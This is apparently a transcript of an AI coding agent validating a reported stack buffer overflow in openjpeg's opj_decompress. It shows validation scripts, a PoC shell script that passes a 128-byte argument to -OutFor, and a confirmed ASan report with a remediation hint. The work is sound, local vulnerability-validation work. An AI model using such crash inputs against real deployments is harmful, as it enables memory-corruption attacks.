+        die(f"missing case metadata: {case_path}")
+
+    check_args = argparse.Namespace(
+        allow_pending_text=False,
+        allow_external_evidence=False,
+        require_runs_for_all=False,
+    )
+    result = check_completion.check_case(out, check_args)
+    if not result.get("complete") and not allow_incomplete:
+        issues = "；".join(str(issue) for issue in result.get("issues", []))
+        die(f"completion gate failed; finish the English report first or pass --allow-incomplete: {issues}")
+
+    manifest = read_json(manifest_path)
+    case_data = read_json(case_path)
+    record = case_data.get("record", {})
+    report_text = report_path.read_text(encoding="utf-8", errors="replace") if report_path.is_file() else ""
+    runs = load_runs(out)
+    status = result.get("status")
+    mode = result.get("mode")
+    status_label = STATUS_LABELS.get(status, status or "未完成")
+    success_line = "成功验证" if status == "confirmed" else "未成功验证"
+    generated = dt.datetime.now(dt.timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+
+    lines = [
+        "# Sanitizer 漏洞验证报告",
+        "",
+        f"- 生成时间: {generated}",
+        f"- 输出目录: `{out}`",
+        "",
+        "## 验证结论",
+        "",
+        f"- 结论: **{success_line}**",
+        f"- 状态: `{status_label}`",
+        f"- 验证模式: `{mode or '未填写'}`",
+        f"- Sanitizer 证据: {sanitizer_evidence(runs)}",
+        f"- 运行次数: {len(runs)}",
+        f"- 原因: {report_reason(report_text)}",
+        "",
+        "## 目标信息",
+        "",
+        f"- 仓库: `{manifest.get('repo', '')}`",
+        f"- Commit: `{manifest.get('repo_commit', '')}`",
+        f"- 初始化时工作区有未提交变更: `{manifest.get('repo_dirty', '')}`",
+        f"- Sanitizer 二进制: `{manifest.get('binary', '')}`",
+        f"- 二进制 SHA-256: `{manifest.get('binary_sha256', '')}`",
+        f"- 记录来源: `{manifest.get('record_source', '')}`",
+        f"- 记录来源类型: `{manifest.get('record_source_type', '')}`",
+        "",
+        "## Case 信息",
+        "",
+        f"- ID: `{record.get('id', '')}`",
+        f"- 文件: `{record.get('file', '')}`",
+        f"- 函数: `{record.get('function', '')}`",
+        f"- 类型: `{record.get('type', '')}`",
+        f"- 说明: {record.get('description') or record.get('notes') or '无'}",
+        "",
+    ]
+
+    harness_used = field_value(report_text, "Harness used")
+    if mode == "library-harness" or yes_like(harness_used):
+        lines.extend(
+            [
+                "## Harness 说明",
+                "",
+                f"- 是否使用自编 harness: {present_or_unknown(harness_used)}",
+                f"- 为什么必须使用 harness: {present_or_unknown(field_value(report_text, 'Harness necessity'))}",
+                f"- 关联 lib/library: {present_or_unknown(field_value(report_text, 'Related library'))}",
+                f"- 关联 API/入口点: {present_or_unknown(field_value(report_text, 'Related library API/entrypoint'))}",
+                f"- 为什么这样写 harness: {present_or_unknown(field_value(report_text, 'Harness design rationale'))}",
+                f"- Harness 证据角色: {present_or_unknown(field_value(report_text, 'Harness evidence role'))}",
+                "",
+            ]
+        )
+
+    lines.extend(
+        [
+            "## 运行与证据",
+            "",
+            "| 序号 | Exit code | Sanitizer | stdout | stderr | run JSON |",
+            "| ---: | ---: | --- | --- | --- | --- |",
+        ]
+    )
+
+    if runs:
+        for idx, run in enumerate(runs, 1):
+            classification = run.get("classification", {})
+            sanitizer = ", ".join(classification.get("sanitizers", [])) if isinstance(classification, dict) else ""
+            stdout = relative_link(out, Path(run.get("stdout", ""))) if run.get("stdout") else ""
+            stderr = relative_link(out, Path(run.get("stderr", ""))) if run.get("stderr") else ""
+            run_json = relative_link(out, Path(run.get("_path", ""))) if run.get("_path") else ""
+            lines.append(
+                f"| {idx} | {md_cell(run.get('exit_code'))} | {md_cell(sanitizer or '无')} | "
+                f"[stdout]({md_cell(stdout)}) | [stderr]({md_cell(stderr)}) | [json]({md_cell(run_json)}) |"
+            )
+    else:
+        lines.append("| - | - | - | - | - | - |")
+
+    lines.extend(
+        [
+            "",
+            "## 报告链接",
+            "",
+            f"- 英文详细报告: [reports/case.md]({relative_link(out, report_path)})",
+
+exec
+/bin/bash -lc "sed -n '1,260p' /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/check_completion.py" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+#!/usr/bin/env python3
+"""Check that a single sanitizer validation case has a final verdict."""
+
+from __future__ import annotations
+
+import argparse
+import json
+import re
+import sys
+from pathlib import Path
+from typing import Any
+
+
+CASE_SUBDIRS = ["workspace", "build", "pocs", "inputs", "runs", "reports", "artifacts", "tmp"]
+FINAL_STATUSES = {"confirmed", "unconfirmed", "ambiguous", "skipped", "blocked"}
+RUN_REQUIRED_STATUSES = {"confirmed", "unconfirmed", "ambiguous"}
+VALIDATION_MODES = {"library-harness", "executable-poc"}
+STATUS_RE = re.compile(
+    r"^\s*(?:[-*]\s*)?(?:\*\*)?(?:status|verdict)(?:\*\*)?\s*:\s*`?([A-Za-z0-9_.-]+)`?",
+    re.IGNORECASE | re.MULTILINE,
+)
+MODE_RE = re.compile(
+    r"^\s*(?:[-*]\s*)?(?:\*\*)?mode(?:\*\*)?\s*:\s*`?([A-Za-z0-9_.-]+)`?",
+    re.IGNORECASE | re.MULTILINE,
+)
+FIELD_RE_TEMPLATE = r"^\s*(?:[-*]\s*)?(?:\*\*)?{label}(?:\*\*)?\s*:\s*(.+?)\s*$"
+
+
+def die(message: str) -> None:
+    print(f"error: {message}", file=sys.stderr)
+    raise SystemExit(2)
+
+
+def read_json(path: Path) -> Any:
+    try:
+        return json.loads(path.read_text(encoding="utf-8"))
+    except json.JSONDecodeError as exc:
+        die(f"{path}: invalid JSON: {exc}")
+
+
+def normalize_token(value: str) -> str:
+    return value.strip().strip("`*_:.").lower()
+
+
+def extract(pattern: re.Pattern[str], text: str) -> str | None:
+    match = pattern.search(text)
+    return normalize_token(match.group(1)) if match else None
+
+
+def extract_field(report_text: str, label: str) -> str:
+    pattern = re.compile(FIELD_RE_TEMPLATE.format(label=re.escape(label)), re.IGNORECASE | re.MULTILINE)
+    match = pattern.search(report_text)
+    return match.group(1).strip() if match else ""
+
+
+def is_empty_field(value: str) -> bool:
+    normalized = value.strip().strip("`*_:.").lower()
+    return normalized in {"", "pending", "none", "n/a", "na", "not applicable", "无", "不适用"}
+
+
+def is_yes_field(value: str) -> bool:
+    normalized = value.strip().strip("`*_:.").lower()
+    return normalized in {"yes", "true", "y", "1", "used", "使用", "是", "有"}
+
+
+def pending_hits(report_text: str) -> list[dict[str, Any]]:
+    hits: list[dict[str, Any]] = []
+    for line_no, line in enumerate(report_text.splitlines(), 1):
+        if "pending" in line.lower():
+            hits.append({"line": line_no, "text": line[:240]})
+    return hits
+
+
+def run_jsons_for(out: Path) -> list[Path]:
+    return sorted((out / "runs").glob("*.run.json"))
+
+
+def load_run_jsons(paths: list[Path]) -> tuple[list[dict[str, Any]], list[str]]:
+    runs: list[dict[str, Any]] = []
+    errors: list[str] = []
+    for path in paths:
+        try:
+            data = json.loads(path.read_text(encoding="utf-8"))
+        except Exception as exc:
+            errors.append(f"{path}: cannot read run JSON: {exc}")
+            continue
+        if not isinstance(data, dict):
+            errors.append(f"{path}: run JSON is not an object")
+            continue
+        runs.append(data)
+    return runs, errors
+
+
+def has_sanitizer_detection(runs: list[dict[str, Any]]) -> bool:
+    for run in runs:
+        classification = run.get("classification", {})
+        if isinstance(classification, dict) and classification.get("sanitizer_detected"):
+            return True
+    return False
+
+
+def check_case(out: Path, args: argparse.Namespace) -> dict[str, Any]:
+    issues: list[str] = []
+    warnings: list[str] = []
+
+    if not out.is_dir():
+        return {"id": "", "status": None, "mode": None, "complete": False, "issues": [f"missing output directory: {out}"], "warnings": []}
+
+    for subdir in CASE_SUBDIRS:
+        path = out / subdir
+        if not path.is_dir():
+            issues.append(f"missing workspace subdirectory: {path}")
+
+    manifest_path = out / "manifest.json"
+    case_path = out / "case.json"
+    if not manifest_path.is_file():
+        issues.append(f"missing manifest: {manifest_path}")
+        manifest = {}
+    else:
+        manifest = read_json(manifest_path)
+
+    if not case_path.is_file():
+        issues.append(f"missing case metadata: {case_path}")
+        case_data = {}
+    else:
+        case_data = read_json(case_path)
+    record = case_data.get("record", {}) if isinstance(case_data, dict) else {}
+
+    report = out / "reports" / "case.md"
+    status: str | None = None
+    mode: str | None = None
+    harness_fields: dict[str, str] = {}
+    if not report.is_file():
+        issues.append(f"missing report: {report}")
+        report_text = ""
+    else:
+        report_text = report.read_text(encoding="utf-8", errors="replace")
+        status = extract(STATUS_RE, report_text)
+        mode = extract(MODE_RE, report_text)
+        harness_fields = {
+            "harness_used": extract_field(report_text, "Harness used"),
+            "harness_necessity": extract_field(report_text, "Harness necessity"),
+            "related_library": extract_field(report_text, "Related library"),
+            "related_library_entrypoint": extract_field(report_text, "Related library API/entrypoint"),
+            "harness_design_rationale": extract_field(report_text, "Harness design rationale"),
+            "harness_evidence_role": extract_field(report_text, "Harness evidence role"),
+        }
+
+        if not status:
+            issues.append(f"missing final Status/Verdict line in report: {report}")
+        elif status == "pending":
+            issues.append(f"report status is still pending: {report}")
+        elif status not in FINAL_STATUSES:
+            issues.append(f"report status {status!r} is not one of: {', '.join(sorted(FINAL_STATUSES))}")
+
+        if not mode:
+            issues.append(f"missing validation Mode line in report: {report}")
+        elif mode == "pending":
+            issues.append(f"validation mode is still pending: {report}")
+        elif mode not in VALIDATION_MODES:
+            issues.append(f"validation mode {mode!r} is not one of: {', '.join(sorted(VALIDATION_MODES))}")
+
+        harness_required = mode == "library-harness" or is_yes_field(harness_fields.get("harness_used", ""))
+        if harness_required:
+            required_harness_fields = [
+                "harness_necessity",
+                "related_library",
+                "related_library_entrypoint",
+                "harness_design_rationale",
+                "harness_evidence_role",
+            ]
+            for field in required_harness_fields:
+                if is_empty_field(harness_fields.get(field, "")):
+                    issues.append(f"harness report is missing required detail: {field}")
+
+        if not args.allow_pending_text:
+            hits = pending_hits(report_text)
+            if hits:
+                shown = "; ".join(f"line {hit['line']}: {hit['text']}" for hit in hits[:5])
+                suffix = "" if len(hits) <= 5 else f"; plus {len(hits) - 5} more"
+                issues.append(f"report still contains pending placeholder text: {shown}{suffix}")
+
+    run_paths = run_jsons_for(out)
+    runs, run_errors = load_run_jsons(run_paths)
+    issues.extend(run_errors)
+
+    if status in RUN_REQUIRED_STATUSES and not run_paths and not args.allow_external_evidence:
+        issues.append(f"status {status!r} requires at least one captured run JSON under {out / 'runs'}")
+
+    if status == "confirmed" and not args.allow_external_evidence and not has_sanitizer_detection(runs):
+        issues.append("confirmed report has no captured sanitizer-detected run JSON")
+
+    if args.require_runs_for_all and not run_paths:
+        issues.append(f"no captured run JSON under {out / 'runs'}")
+
+    if status in {"skipped", "blocked"} and not run_paths:
+        warnings.append(f"status {status!r} has no captured run; acceptable if the report explains why")
+
+    return {
+        "id": case_data.get("id", ""),
+        "file": record.get("file", ""),
+        "function": record.get("function", ""),
+        "type": record.get("type", ""),
+        "status": status,
+        "mode": mode,
+        "harness": harness_fields,
+        "complete": not issues,
+        "ok": not issues,
+        "issues": issues,
+        "warnings": warnings,
+        "out": str(out),
+        "report": str(report),
+        "zh_report": str(out / "summary.zh.md"),
+        "result_json": str(out / "result.json"),
+        "run_count": len(run_paths),
+        "sanitizer_detected": has_sanitizer_detection(runs),
+        "binary": manifest.get("binary", ""),
+        "repo": manifest.get("repo", ""),
+        "repo_commit": manifest.get("repo_commit", ""),
+    }
+
+
+def print_text(result: dict[str, Any]) -> None:
+    marker = "PASS" if result["complete"] else "FAIL"
+    print(f"Completion check: {marker}")
+    print(f"Case: {result.get('id') or '<unknown>'}")
+    print(f"Status: {result.get('status') or 'missing'}")
+    print(f"Validation mode: {result.get('mode') or 'missing'}")
+    print(f"Runs: {result.get('run_count', 0)}")
+    print()
+    for issue in result.get("issues", []):
+        print(f"- {issue}")
+    for warning in result.get("warnings", []):
+        print(f"- warning: {warning}")
+
+
+def check_zh_report(out: Path, args: argparse.Namespace, result: dict[str, Any]) -> None:
+    summary_path = Path(args.zh_report).resolve() if args.zh_report else out / "summary.zh.md"
+    issues: list[str] = []
+    if not summary_path.is_file():
+        issues.append(f"missing Chinese report: {summary_path}")
+    elif summary_path.stat().st_size == 0:
+        issues.append(f"Chinese report is empty: {summary_path}")
+    else:
+        summary_text = summary_path.read_text(encoding="utf-8", errors="replace")
+        for term in ["验证结论", "成功验证", "未成功验证"]:
+            if term not in summary_text:
+                issues.append(f"Chinese report missing required term: {term}")
+        harness = result.get("harness", {})
+        harness_used = harness.get("harness_used", "") if isinstance(harness, dict) else ""
+        if result.get("mode") == "library-harness" or is_yes_field(str(harness_used)):
+            for term in ["Harness 说明", "为什么必须使用 harness", "关联 lib/library", "为什么这样写 harness"]:
+                if term not in summary_text:
+                    issues.append(f"Chinese report missing required harness term: {term}")
+    if issues:
+        result["complete"] = False
+        result["ok"] = False
+        result.setdefault("issues", []).extend(issues)
+
+
+
+exec
+/bin/bash -lc "sed -n '1,240p' /home/kery-qi/yf/openjpeg/row-validation-output/case-005/summary.runs.md" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+# Sanitizer Validation Run Summary
+
+- Repository: /home/kery-qi/yf/openjpeg
+- Commit: 6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+- Binary: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
+- Binary SHA-256: 80c40c53e9f7d1eee58e402901ba44848a07e073b0facfe73535d52c6712bc7c
+- Case: case-005
+- File: src/bin/jp2/opj_decompress.c
+- Function: parse_cmdline_decoder
+- Type: Buffer Overflow
+- Runs: 3
+- Sanitizer detected: ASan
+
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..7a372a58995c816af6d9649280d93c0b32578f75
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"
+
+codex
+The completion gate extracts `Status` and `Mode` directly from `reports/case.md`, and the Chinese report generator will derive its summary from that file and the run JSONs. I’m replacing the template with a filled report now.
+apply patch
+patch: completed
+/home/kery-qi/yf/openjpeg/row-validation-output/case-005/reports/case.md
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..7a372a58995c816af6d9649280d93c0b32578f75
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"
+diff --git a/row-validation-output/case-005/reports/case.md b/row-validation-output/case-005/reports/case.md
+index ab2617b039571d2c1c9a490feab93fb9b0a152a4..4114494276e81b052ecc6377dfdecef8043a3860
+--- a/row-validation-output/case-005/reports/case.md
++++ b/row-validation-output/case-005/reports/case.md
+@@ -2,9 +2,9 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: ASan stack-buffer-overflow in `parse_cmdline_decoder`.
++- Reason: The sanitizer-built `opj_decompress` executable reproducibly reports a stack write past the fixed 50-byte `outformat` buffer when `-OutFor` receives a 128-byte argument.
+ 
+ ## Target
+ 
+@@ -13,23 +13,23 @@
+ - Worktree dirty at init: True
+ - Binary: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
+ - Binary SHA-256: 80c40c53e9f7d1eee58e402901ba44848a07e073b0facfe73535d52c6712bc7c
+-- Sanitizer family: 
++- Sanitizer family: ASan
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `src/bin/jp2/opj_decompress.c` is compiled directly into the `opj_decompress` CLI target; confirmation must come from running that sanitizer-built executable.
++- Confirming target: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
++- Auxiliary harness used: No
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: No
++- Harness necessity: Not applicable; the vulnerable parser is executable-contained CLI code.
++- Related library: Not applicable
++- Related library API/entrypoint: Not applicable
++- Harness design rationale: Not applicable
++- Harness evidence role: Not applicable
+ 
+ ## Workspace
+ 
+@@ -40,7 +40,7 @@
+ - Input directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs
+ - Run directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs
+ - Artifact directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: Source checkout `/home/kery-qi/yf/openjpeg` and sanitizer build `/home/kery-qi/yf/openjpeg/build/bin`.
+ 
+ ## Case
+ 
+@@ -48,32 +48,34 @@
+ - File: src/bin/jp2/opj_decompress.c
+ - Function: parse_cmdline_decoder
+ - Type: Buffer Overflow
+-- Notes: 
++- Notes: CSV row 5 provided only file, function, id, and type.
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Files: `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs/run_outfor_overflow.sh`; payload `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs/outfor_128.txt` (SHA-256 `63af390d9b5d360782708d94d00f7832ee0b296e0988340fdce06b7e8a6b6024`).
++- Command: `python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --timeout 10 -- bash pocs/run_outfor_overflow.sh`
++- Executed target command: `/home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"`
++- Working directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005
++- Environment: `ASAN_OPTIONS=abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1`; `UBSAN_OPTIONS=halt_on_error=1:print_stacktrace=1`; `MSAN_OPTIONS=halt_on_error=1:symbolize=1`; `TSAN_OPTIONS=halt_on_error=1`; `LSAN_OPTIONS=detect_leaks=0`
++- Timeout: 10 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run logs: `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173527Z.stderr.txt` and `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173546Z.stderr.txt`
++- Exit code: `-6` in the ASan-confirming runs
++- Sanitizer kind: ASan
++- Relevant excerpt: `ERROR: AddressSanitizer: stack-buffer-overflow`; `WRITE of size 130`; `outformat` is shown as `[464, 514)` with the access at offset `514`, overflowing that variable.
++- Relevant stack/source frames: `vsprintf`; `sprintf`; `parse_cmdline_decoder /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:699:13`; `main /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:1365:9`
++- Source link: `src/bin/jp2/opj_decompress.c:697-699` declares `char outformat[50]`, assigns `of = opj_optarg`, then calls `sprintf(outformat, ".%s", of)` without bounding the argument length.
+ 
+ ## Reasoning
+ 
+-pending
++The case is confirmed. `parse_cmdline_decoder` handles the executable option `-OutFor` by formatting the user-controlled option argument into a fixed 50-byte stack buffer with `sprintf`. The PoC supplies 128 `A` characters as the option value. ASan reports a 130-byte stack write in `sprintf`, with the stack trace pointing directly to `parse_cmdline_decoder` at line 699 and the frame layout identifying `outformat` as the overflowed object. The same sanitizer finding was captured in repeated executable runs, satisfying the executable validation constraint.
+ 
+ ## Limitations
+ 
+-pending
++The first attempted run used `--OutFor`, but this project accepts single-hyphen long options and rejected that spelling before reaching the vulnerable branch. The confirming evidence uses the documented `-OutFor` syntax. No custom harness was used. The repository was dirty at initialization because generated build and validation-output files were present.
+ 
+ ## Remediation Hint
+ 
+-pending
++Replace the unbounded `sprintf(outformat, ".%s", of)` with a bounded copy/format operation that checks `strlen(of) + 2 <= sizeof(outformat)` before writing, and reject overly long `-OutFor` values with a clear parse error.
+
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..7a372a58995c816af6d9649280d93c0b32578f75
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"
+diff --git a/row-validation-output/case-005/reports/case.md b/row-validation-output/case-005/reports/case.md
+index ab2617b039571d2c1c9a490feab93fb9b0a152a4..4114494276e81b052ecc6377dfdecef8043a3860
+--- a/row-validation-output/case-005/reports/case.md
++++ b/row-validation-output/case-005/reports/case.md
+@@ -2,9 +2,9 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: ASan stack-buffer-overflow in `parse_cmdline_decoder`.
++- Reason: The sanitizer-built `opj_decompress` executable reproducibly reports a stack write past the fixed 50-byte `outformat` buffer when `-OutFor` receives a 128-byte argument.
+ 
+ ## Target
+ 
+@@ -13,23 +13,23 @@
+ - Worktree dirty at init: True
+ - Binary: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
+ - Binary SHA-256: 80c40c53e9f7d1eee58e402901ba44848a07e073b0facfe73535d52c6712bc7c
+-- Sanitizer family: 
++- Sanitizer family: ASan
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `src/bin/jp2/opj_decompress.c` is compiled directly into the `opj_decompress` CLI target; confirmation must come from running that sanitizer-built executable.
++- Confirming target: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
++- Auxiliary harness used: No
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: No
++- Harness necessity: Not applicable; the vulnerable parser is executable-contained CLI code.
++- Related library: Not applicable
++- Related library API/entrypoint: Not applicable
++- Harness design rationale: Not applicable
++- Harness evidence role: Not applicable
+ 
+ ## Workspace
+ 
+@@ -40,7 +40,7 @@
+ - Input directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs
+ - Run directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs
+ - Artifact directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: Source checkout `/home/kery-qi/yf/openjpeg` and sanitizer build `/home/kery-qi/yf/openjpeg/build/bin`.
+ 
+ ## Case
+ 
+@@ -48,32 +48,34 @@
+ - File: src/bin/jp2/opj_decompress.c
+ - Function: parse_cmdline_decoder
+ - Type: Buffer Overflow
+-- Notes: 
++- Notes: CSV row 5 provided only file, function, id, and type.
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Files: `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs/run_outfor_overflow.sh`; payload `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs/outfor_128.txt` (SHA-256 `63af390d9b5d360782708d94d00f7832ee0b296e0988340fdce06b7e8a6b6024`).
++- Command: `python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --timeout 10 -- bash pocs/run_outfor_overflow.sh`
++- Executed target command: `/home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"`
++- Working directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005
++- Environment: `ASAN_OPTIONS=abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1`; `UBSAN_OPTIONS=halt_on_error=1:print_stacktrace=1`; `MSAN_OPTIONS=halt_on_error=1:symbolize=1`; `TSAN_OPTIONS=halt_on_error=1`; `LSAN_OPTIONS=detect_leaks=0`
++- Timeout: 10 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run logs: `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173527Z.stderr.txt` and `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173546Z.stderr.txt`
++- Exit code: `-6` in the ASan-confirming runs
++- Sanitizer kind: ASan
++- Relevant excerpt: `ERROR: AddressSanitizer: stack-buffer-overflow`; `WRITE of size 130`; `outformat` is shown as `[464, 514)` with the access at offset `514`, overflowing that variable.
++- Relevant stack/source frames: `vsprintf`; `sprintf`; `parse_cmdline_decoder /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:699:13`; `main /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:1365:9`
++- Source link: `src/bin/jp2/opj_decompress.c:697-699` declares `char outformat[50]`, assigns `of = opj_optarg`, then calls `sprintf(outformat, ".%s", of)` without bounding the argument length.
+ 
+ ## Reasoning
+ 
+-pending
++The case is confirmed. `parse_cmdline_decoder` handles the executable option `-OutFor` by formatting the user-controlled option argument into a fixed 50-byte stack buffer with `sprintf`. The PoC supplies 128 `A` characters as the option value. ASan reports a 130-byte stack write in `sprintf`, with the stack trace pointing directly to `parse_cmdline_decoder` at line 699 and the frame layout identifying `outformat` as the overflowed object. The same sanitizer finding was captured in repeated executable runs, satisfying the executable validation constraint.
+ 
+ ## Limitations
+ 
+-pending
++The first attempted run used `--OutFor`, but this project accepts single-hyphen long options and rejected that spelling before reaching the vulnerable branch. The confirming evidence uses the documented `-OutFor` syntax. No custom harness was used. The repository was dirty at initialization because generated build and validation-output files were present.
+ 
+ ## Remediation Hint
+ 
+-pending
++Replace the unbounded `sprintf(outformat, ".%s", of)` with a bounded copy/format operation that checks `strlen(of) + 2 <= sizeof(outformat)` before writing, and reject overly long `-OutFor` values with a clear parse error.
+
+codex
+The English report is filled with the executable-mode rationale, PoC command, run logs, ASan stack frames, and source-level reasoning. I’m running the pre-ZH completion check now.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/check_completion.py --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+Completion check: PASS
+Case: case-005
+Status: confirmed
+Validation mode: executable-poc
+Runs: 3
+
+
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
